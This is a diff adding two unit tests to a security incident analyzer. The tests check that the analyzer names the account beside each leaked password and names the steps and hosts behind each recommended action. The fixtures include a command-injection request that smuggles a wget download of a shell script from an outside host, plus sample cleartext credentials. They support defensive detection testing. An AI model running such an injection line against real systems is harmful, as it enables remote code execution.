@@ -450,6 +450,13 @@ class SummaryPartsTest(unittest.TestCase):
         s = self.step(1, "Credential in clear", [text])
         self.assertEqual(incident.cred_kinds([s]), ["password of CORP\\jdoe"])
 
+    def test_a_password_field_is_named_by_the_account_beside_it(self):
+        # field digest v21: '… password":"****","username":"x:…' read "password on <hosts>", no account named
+        from voyager.analyzers import incident
+        s = self.step(1, "Credential in clear", ['… password":"****","username":"jdoe:0a1b2c3d4e5f60 …',
+                                                  'user=asmith&passwd=**** HTTP/1.1', "db_password=****"])
+        self.assertEqual(incident.cred_kinds([s]), ["password of jdoe", "passwd of asmith", "db_password"])
+
     def test_a_pattern_keeps_the_hosts_of_each_payload(self):
         from voyager.analyzers import incident
         gs = incident.patterns({("curl -u a1:**** x", "run as a process"): [2, 5.0, {"app-01"}],
@@ -608,6 +615,22 @@ class NoLinkTest(unittest.TestCase):
         self.assertNotIn("Path traversal", start)
         crit = dict(incident.scope(res, model))["Criterion: How it started"]
         self.assertIn("at least half the period", crit)
+
+    def test_each_action_names_its_steps_and_hosts(self):
+        # field digest v21: "Rotate every credential and key that appeared in clear" left the reader to find which
+        # steps and hosts each action is about
+        from voyager.analyzers import incident
+
+        def step(i, rule, title, host, t):
+            return {"id": f"d{i}", "rule": rule, "title": title, "source": "web", "t0": t, "t1": t, "count": 1,
+                    "sev": "high", "criterion": "", "detail": "", "hits": [i]}
+        res = {"hits": [{"t": 100, "host": "web-01", "raw": "password=Winter2026x"},
+                        {"t": 200, "host": "app-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"}],
+               "findings": [step(0, "leak.secret", "Credential in clear", "web-01", 100),
+                            step(1, "web.cmd", "Command injection", "app-01", 200)]}
+        acts = incident.actions(incident.build(res, set()))
+        self.assertIn(("Credential access (step 1 on web-01)",), [(k,) for k, _ in acts])
+        self.assertIn(("Execution (step 2 on app-01)",), [(k,) for k, _ in acts])
 
     def test_changes_are_told_as_bursts_holding_the_steps(self):
         # owner, shapes #1, 2026-12-10: the activity centres on when new logs appeared and a window that stayed very
